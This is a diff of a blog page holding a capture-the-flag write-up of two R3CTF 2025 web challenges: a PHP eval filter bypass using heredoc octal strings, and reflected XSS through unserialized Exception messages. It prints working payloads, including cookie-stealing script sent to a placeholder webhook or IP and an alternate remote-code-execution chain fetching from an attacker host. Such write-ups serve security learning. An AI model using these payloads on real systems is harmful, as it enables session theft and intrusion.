@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -493,7 +493,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>Try our secure eval function</p>
 <h3 id="analysis">Analysis</h3>
 <p>For this challenge, we are given the source code and an instance URL.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (<span style="color:#a6e22e">isset</span>($_GET[<span style="color:#e6db74">&#39;input&#39;</span>])) {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">echo</span> <span style="color:#e6db74">&#39;&lt;div class=&#34;output&#34;&gt;&#39;</span>;
 </span></span><span style="display:flex;"><span>
@@ -528,7 +528,7 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span><span style="color:#75715e">?&gt;</span><span style="color:#960050;background-color:#1e0010">
 </span></span></span></code></pre></div><p>This is the php code that is executed on the server. It takes one argument <code>input</code> and after a few filtrations, executes <code>eval</code> function. A few special characters are removed and our input, ideally a function name, is appended with &ldquo;();&rdquo; executing the function when eval is called. This means that our input is being passed to php&rsquo;s eval function but we have to bypass the restrictions to figure out how to get the flag.</p>
 <p>The docker-entrypoint.sh reveals that the flag is located at <code>/flag</code>.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>...
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>...
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">else</span>
 </span></span><span style="display:flex;"><span>    INSERT_FLAG<span style="color:#f92672">=</span><span style="color:#e6db74">&#34;flag{TEST_Dynamic_FLAG}&#34;</span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">fi</span>
@@ -543,28 +543,29 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 </span></span><span style="display:flex;"><span>...
 </span></span></code></pre></div><p>Due to the filtering out of paranthesis, we are not able to call functions with any arguments passed through parameters but we can use <a href="https://www.php.net/manual/en/reserved.keywords.php" target="_blank">language constructs</a> like echo, include etc which do not need parantheisis.</p>
 <p>Giving <code>input=&quot;echo s; echo time&quot;</code> results in <code>eval(&quot;echo s; echo time();&quot;)</code> getting executed
-<img src="image-8.png" alt="echo string">
+<img src="/posts/r3ctf-2025/image-8.png" alt="echo string">
 If we were able to bypass string filtering(quotes and double quotes being removed) and slashes being filtered, we could make use of a payload like the following to read the flag file.
-<img src="image-9.png" alt="try to read flag"></p>
+<img src="/posts/r3ctf-2025/image-9.png" alt="try to read flag"></p>
 <h3 id="exploitation">Exploitation</h3>
 <p>Searching up php filter bypasses, we land on this - <a href="https://gist.github.com/ChrisPritchard/50ef7a6c79a2386037a77ccc4709d1ff" target="_blank">php-filter-bypass-noletters-or-quotes</a>. This gist mentions the use of php <a href="https://www.php.net/manual/en/language.types.string.php#language.types.string.syntax.heredoc" target="_blank">heredoc syntax</a> which is one of the 4 ways of specifying string literals in php as mentioned <a href="https://www.php.net/manual/en/language.types.string.php" target="_blank">here</a>. None of the operators needed for heredocs are filtered and hence we can use this to craft a string.</p>
 <p>First we convert the final string we need, ie. &ldquo;/flag&rdquo;, into octal
-<img src="image-2.png" alt="convert ascii to octal">
+<img src="/posts/r3ctf-2025/image-2.png" alt="convert ascii to octal">
 Then craft the payload and check whether we get the intended result.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">echo</span> <span style="color:#e6db74">&lt;&lt;&lt;</span><span style="color:#e6db74">_</span><span style="color:#e6db74">
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">echo</span> <span style="color:#e6db74">&lt;&lt;&lt;</span><span style="color:#e6db74">_</span><span style="color:#e6db74">
 </span></span></span><span style="display:flex;"><span><span style="color:#e6db74">\057\146\154\141\147
-</span></span></span><span style="display:flex;"><span><span style="color:#e6db74"></span><span style="color:#e6db74">_</span>;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">_</span>;
 </span></span></code></pre></div><p>This results in the string &ldquo;/flag&rdquo;.</p>
 <p>URL encode the payload.
-<img src="image-3.png" alt="url encode the payload"></p>
+<img src="/posts/r3ctf-2025/image-3.png" alt="url encode the payload"></p>
 <p>Testing it on the challenge server reveals that the string &ldquo;/flag&rdquo; is now being echo&rsquo;ed and all we need to do now is do <code>include</code> instead of <code>echo</code>.
 <code>http://s1.r3.ret.sh.cn:30880/?input=echo%20%3C%3C%3C_%0A%5C057%5C146%5C154%5C141%5C147%20%0A_;%20echo%20time</code>
-<img src="image-1.png" alt="craft string"></p>
+<img src="/posts/r3ctf-2025/image-1.png" alt="craft string"></p>
 <h3 id="final-exploit">Final Exploit</h3>
 <p><code>http://s1.r3.ret.sh.cn:30880/?input=include%20%3C%3C%3C_%0A%5C057%5C146%5C154%5C141%5C147%0A_;%20echo%20time</code>
-<img src="image.png" alt="gotflag"></p>
+<img src="/posts/r3ctf-2025/image.png" alt="gotflag"></p>
 <blockquote>
-<p>Flag = R3CTF{N0_FILt3r_Is_S4F3_3SP3Cl4ILy_ln_PhP-so-my-frl3Nd-donT_TRy-3v4l_1n_Y0ur_Pr0duct10n_Cod30}</p></blockquote>
+<p>Flag = R3CTF{N0_FILt3r_Is_S4F3_3SP3Cl4ILy_ln_PhP-so-my-frl3Nd-donT_TRy-3v4l_1n_Y0ur_Pr0duct10n_Cod30}</p>
+</blockquote>
 <h2 id="silent-profit">Silent Profit</h2>
 <p><strong>Challenge points</strong>: 200
 <strong>No. of solves</strong>: 56</p>
@@ -574,40 +575,41 @@ Then craft the payload and check whether we get the intended result.</p>
 <p>Once again, we are provided with the source code for the challenge and an instance URL. This time, the challenge contains two services, <code>challenge</code> and <code>xssbot</code> which hints that we need to exploit xss to get the flag for this challenge.</p>
 <p>Looking at bot.js, it is pretty straightforward - the bot visits the url that we submited through post request to /report, provided that the url starts with &ldquo;http://challenge/&rdquo;. Before the bot visits the url, a cookie called &ldquo;flag&rdquo; is set with the flag for the challenge.</p>
 <p>The <code>challenge</code> service contains just three lines of php code in which we are supposed to hunt for xss 🙂.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span> 
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span> 
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">show_source</span>(<span style="color:#66d9ef">__FILE__</span>);
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">unserialize</span>($_GET[<span style="color:#e6db74">&#39;data&#39;</span>]);
 </span></span></code></pre></div><p>The Docker image it is running on is &ldquo;php:8-apache&rdquo; and the php version that is running is &ldquo;PHP 8.4.10&rdquo; which is the latest version.</p>
 <p>Coming back to the source code, php <a href="https://www.php.net/manual/en/function.unserialize.php" target="_blank">unserialize</a> is notorious for <a href="https://portswigger.net/web-security/deserialization/exploiting" target="_blank">deserialization bugs</a> but the problem here is that there does not seem to be any apparent gadget that we can make use of and the unserialized data is not actually being echo&rsquo;d on the page also.</p>
 <p>One thing of note here is that when we visit the page by default, there is a warning due to undefined array key. This indicates that errors are being refleced which may be used to reflect our xss payload.
-<img src="image-10.png" alt="default error"></p>
+<img src="/posts/r3ctf-2025/image-10.png" alt="default error"></p>
 <h3 id="exploitation-1">Exploitation</h3>
 <p>To find possible gadgets we can use get_declared_classes function but not all classes can be unserialized. The following is a script generated by chatgpt to find out the list of classes that can be unserialized.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?</span><span style="color:#a6e22e">php</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>$classes <span style="color:#f92672">=</span> <span style="color:#a6e22e">get_declared_classes</span>();
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">foreach</span> ($classes <span style="color:#66d9ef">as</span> $class) {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">try</span> {
 </span></span><span style="display:flex;"><span>        $payload <span style="color:#f92672">=</span> <span style="color:#a6e22e">sprintf</span>(<span style="color:#e6db74">&#39;O:%d:&#34;%s&#34;:0:{}&#39;</span>, <span style="color:#a6e22e">strlen</span>($class), $class);
 </span></span><span style="display:flex;"><span>        <span style="color:#a6e22e">unserialize</span>($payload);
-</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">echo</span> <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">$class\n</span><span style="color:#e6db74">&#34;</span>;
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">echo</span> <span style="color:#e6db74">&#34;</span><span style="color:#e6db74">$class</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>;
 </span></span><span style="display:flex;"><span>    } <span style="color:#66d9ef">catch</span> (<span style="color:#a6e22e">Throwable</span> $e) {
 </span></span><span style="display:flex;"><span>        <span style="color:#75715e">//echo &#34;[❌] $class cannot be unserialized: &#34; . $e-&gt;getMessage() . &#34;\n&#34;;
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    }
+</span></span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>}
-</span></span></code></pre></div><p><img src="image-11.png" alt="unserializable classes">
+</span></span></code></pre></div><p><img src="/posts/r3ctf-2025/image-11.png" alt="unserializable classes">
 My plan was to have a script to generate serialized payloads of all these classes and check to see if any of them output anything with just <code>unserialize()</code> and no <code>echo unserialize()</code> but just by chance, the first test payload that I tried(again, generated by chatgpt) threw an error in the way I wanted it to.
 <code>unserialize('O:9:&quot;Exception&quot;:1:{s:8:&quot;*message&quot;;s:25:&quot;&lt;script&gt;alert(1)&lt;/script&gt;&quot;;}');</code>
-<img src="image-4.png" alt="reflected message">
+<img src="/posts/r3ctf-2025/image-4.png" alt="reflected message">
 Trying this on the challenge URL after changing &ldquo;*message&rdquo; to xss payload resulted in the payload getting renderred on the page.
-<img src="image-5.png" alt="reflected xss in error msg"></p>
+<img src="/posts/r3ctf-2025/image-5.png" alt="reflected xss in error msg"></p>
 <p>We can modify this to include the code which exfiltrates the cookie to our webhook, URL encode it, and send it to the admin bot to get the flag.
-<img src="image-6.png" alt="url encode payload"></p>
+<img src="/posts/r3ctf-2025/image-6.png" alt="url encode payload"></p>
 <h3 id="final-exploit-1">Final Exploit</h3>
 <p><code>O:9:&quot;Exception&quot;:1:{s:113:&quot;*&lt;script&gt;window.location='&lt;webhook_url&gt;/?x='+document.cookie&lt;/script&gt;&quot;;s:25:&quot;&lt;script&gt;alert(1)&lt;/script&gt;&quot;;}</code></p>
-<p><img src="image-7.png" alt="gotflag"></p>
+<p><img src="/posts/r3ctf-2025/image-7.png" alt="gotflag"></p>
 <blockquote>
-<p>Flag = R3CTF{WONt-Fix_dEFIniTELy_N0T_4-s3cuRITy-I5sUe-452}</p></blockquote>
+<p>Flag = R3CTF{WONt-Fix_dEFIniTELy_N0T_4-s3cuRITy-I5sUe-452}</p>
+</blockquote>
 
 
 
@@ -616,20 +618,20 @@ Trying this on the challenge URL after changing &ldquo;*message&rdquo; to xss pa
    <p><strong>Evalgelist</strong></p>
 <p>Alternate solutions:
 <a href="https://discord.com/channels/1207627666342281236/1391444993209532416/1391600625069981727" target="_blank">link</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">echo</span> <span style="color:#66d9ef">include</span> [<span style="color:#66d9ef">__FILE__</span>][<span style="color:#ae81ff">0</span>][<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span>[<span style="color:#a6e22e">flag</span>][<span style="color:#ae81ff">0</span>]; <span style="color:#a6e22e">time</span> <span style="color:#75715e"># =&gt; echo include &#34;/flag&#34;; time();
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">echo</span> <span style="color:#66d9ef">include</span> [<span style="color:#66d9ef">__FILE__</span>][<span style="color:#ae81ff">0</span>][<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span>[<span style="color:#a6e22e">flag</span>][<span style="color:#ae81ff">0</span>]; <span style="color:#a6e22e">time</span> <span style="color:#75715e"># =&gt; echo include &#34;/flag&#34;; time();
 </span></span></span></code></pre></div><p><a href="https://discord.com/channels/1207627666342281236/1391444993209532416/1391603184065314867" target="_blank">link</a> (no need to octal encode whole payload, just the &ldquo;/&rdquo;)</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">include</span> <span style="color:#f92672">&lt;&lt;&lt;</span><span style="color:#a6e22e">___</span><span style="color:#f92672">%</span><span style="color:#ae81ff">0</span><span style="color:#a6e22e">Df\x2flag</span><span style="color:#f92672">%</span><span style="color:#ae81ff">0</span><span style="color:#a6e22e">D___</span>;<span style="color:#f92672">%</span><span style="color:#ae81ff">0</span><span style="color:#a6e22e">Da</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">include</span> <span style="color:#f92672">&lt;&lt;&lt;</span><span style="color:#a6e22e">___</span><span style="color:#f92672">%</span><span style="color:#ae81ff">0</span><span style="color:#a6e22e">Df\x2flag</span><span style="color:#f92672">%</span><span style="color:#ae81ff">0</span><span style="color:#a6e22e">D___</span>;<span style="color:#f92672">%</span><span style="color:#ae81ff">0</span><span style="color:#a6e22e">Da</span>
 </span></span></code></pre></div><p><a href="https://discord.com/channels/1207627666342281236/1391444993209532416/1391603442010820689" target="_blank">link</a>(Nice sol using concat chrs frm php constants)</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">require</span> <span style="color:#a6e22e">PHP_CONFIG_FILE_SCAN_DIR</span>[<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_SAPI</span>[<span style="color:#ae81ff">4</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_CONFIG_FILE_SCAN_DIR</span>[<span style="color:#ae81ff">9</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_CONFIG_FILE_SCAN_DIR</span>[<span style="color:#ae81ff">8</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_SAPI</span>[<span style="color:#ae81ff">6</span>]; <span style="color:#a6e22e">time</span> <span style="color:#f92672">=&gt;</span> <span style="color:#66d9ef">require</span> <span style="color:#f92672">/</span><span style="color:#a6e22e">flag</span> ; <span style="color:#a6e22e">time</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">require</span> <span style="color:#a6e22e">PHP_CONFIG_FILE_SCAN_DIR</span>[<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_SAPI</span>[<span style="color:#ae81ff">4</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_CONFIG_FILE_SCAN_DIR</span>[<span style="color:#ae81ff">9</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_CONFIG_FILE_SCAN_DIR</span>[<span style="color:#ae81ff">8</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">PHP_SAPI</span>[<span style="color:#ae81ff">6</span>]; <span style="color:#a6e22e">time</span> <span style="color:#f92672">=&gt;</span> <span style="color:#66d9ef">require</span> <span style="color:#f92672">/</span><span style="color:#a6e22e">flag</span> ; <span style="color:#a6e22e">time</span>
 </span></span></code></pre></div><p><a href="https://discord.com/channels/1207627666342281236/1391444993209532416/1391611704974250157" target="_blank">link</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">include</span> <span style="color:#a6e22e">DIRECTORY_SEPARATOR</span> <span style="color:#f92672">.</span> <span style="color:#a6e22e">flag</span>;<span style="color:#75715e">#
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#66d9ef">include</span> <span style="color:#a6e22e">DIRECTORY_SEPARATOR</span> <span style="color:#f92672">.</span> <span style="color:#a6e22e">flag</span>;<span style="color:#75715e">#
 </span></span></span></code></pre></div><p><a href="https://discord.com/channels/1207627666342281236/1391444993209532416/1391633937679515719" target="_blank">link</a>(RCE)</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">/?+</span><span style="color:#a6e22e">channel</span><span style="color:#f92672">-</span><span style="color:#a6e22e">discover</span><span style="color:#f92672">+</span><span style="color:#a6e22e">YOUR_WEBSITE</span><span style="color:#f92672">:</span><span style="color:#ae81ff">7777</span><span style="color:#f92672">/?/&amp;</span><span style="color:#a6e22e">input</span><span style="color:#f92672">=</span><span style="color:#66d9ef">const</span> <span style="color:#66d9ef">a</span><span style="color:#f92672">=</span><span style="color:#66d9ef">__DIR__</span>;<span style="color:#66d9ef">const</span> <span style="color:#66d9ef">f</span><span style="color:#f92672">=</span><span style="color:#66d9ef">__FILE__</span>;<span style="color:#66d9ef">require</span> <span style="color:#a6e22e">pearcmd</span><span style="color:#f92672">.</span><span style="color:#a6e22e">f</span>[<span style="color:#ae81ff">19</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">php</span>;<span style="color:#a6e22e">strlen</span><span style="color:#f92672">/&amp;</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">/?+</span><span style="color:#a6e22e">channel</span><span style="color:#f92672">-</span><span style="color:#a6e22e">discover</span><span style="color:#f92672">+</span><span style="color:#a6e22e">YOUR_WEBSITE</span><span style="color:#f92672">:</span><span style="color:#ae81ff">7777</span><span style="color:#f92672">/?/&amp;</span><span style="color:#a6e22e">input</span><span style="color:#f92672">=</span><span style="color:#66d9ef">const</span> <span style="color:#66d9ef">a</span><span style="color:#f92672">=</span><span style="color:#66d9ef">__DIR__</span>;<span style="color:#66d9ef">const</span> <span style="color:#66d9ef">f</span><span style="color:#f92672">=</span><span style="color:#66d9ef">__FILE__</span>;<span style="color:#66d9ef">require</span> <span style="color:#a6e22e">pearcmd</span><span style="color:#f92672">.</span><span style="color:#a6e22e">f</span>[<span style="color:#ae81ff">19</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">php</span>;<span style="color:#a6e22e">strlen</span><span style="color:#f92672">/&amp;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">/?</span><span style="color:#a6e22e">input</span><span style="color:#f92672">=</span><span style="color:#66d9ef">const</span> <span style="color:#66d9ef">a</span><span style="color:#f92672">=</span><span style="color:#66d9ef">__DIR__</span>;<span style="color:#66d9ef">const</span> <span style="color:#66d9ef">f</span><span style="color:#f92672">=</span><span style="color:#66d9ef">__FILE__</span>;<span style="color:#66d9ef">require</span> <span style="color:#a6e22e">a</span>[<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">tmp</span><span style="color:#f92672">.</span><span style="color:#a6e22e">a</span>[<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">pear</span><span style="color:#f92672">.</span><span style="color:#a6e22e">a</span>[<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">temp</span><span style="color:#f92672">.</span><span style="color:#a6e22e">a</span>[<span style="color:#ae81ff">0</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">channel</span><span style="color:#f92672">.</span><span style="color:#a6e22e">f</span>[<span style="color:#ae81ff">19</span>]<span style="color:#f92672">.</span><span style="color:#a6e22e">xml</span>;<span style="color:#a6e22e">strlen</span><span style="color:#f92672">&amp;</span><span style="color:#a6e22e">cmd</span><span style="color:#f92672">=</span><span style="color:#a6e22e">cat</span> <span style="color:#f92672">/</span><span style="color:#a6e22e">flag</span>
 </span></span></code></pre></div><p><strong>Silent Profit</strong></p>
 <p>Intended solution from <a href="https://discord.com/channels/1207627666342281236/1391445326157582407/1391697418097131580" target="_blank">discord</a></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>/?data=O:5:&#34;Error&#34;:1:{s:96:&#34;&lt;<span style="color:#f92672">script</span>&gt;<span style="color:#a6e22e">fetch</span>([<span style="color:#f92672">%</span><span style="color:#ae81ff">27</span><span style="color:#f92672">/</span><span style="color:#960050;background-color:#1e0010">/{IP:PORT}?%27,document.cookie])</span>&lt;/<span style="color:#f92672">script</span>&gt;&#34;;b:0;}
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-html" data-lang="html"><span style="display:flex;"><span>/?data=O:5:&#34;Error&#34;:1:{s:96:&#34;&lt;<span style="color:#f92672">script</span>&gt;<span style="color:#a6e22e">fetch</span>([<span style="color:#f92672">%</span><span style="color:#ae81ff">27</span><span style="color:#f92672">/</span><span style="color:#960050;background-color:#1e0010">/{IP:PORT}?%27,document.cookie])</span>&lt;/<span style="color:#f92672">script</span>&gt;&#34;;b:0;}
 </span></span></code></pre></div><p>Deep dive + alternate solution - <a href="https://siunam321.github.io/ctf/R3CTF-2025/Web/Silent-Profit/" target="_blank">https://siunam321.github.io/ctf/R3CTF-2025/Web/Silent-Profit/</a></p>
 
 </details>
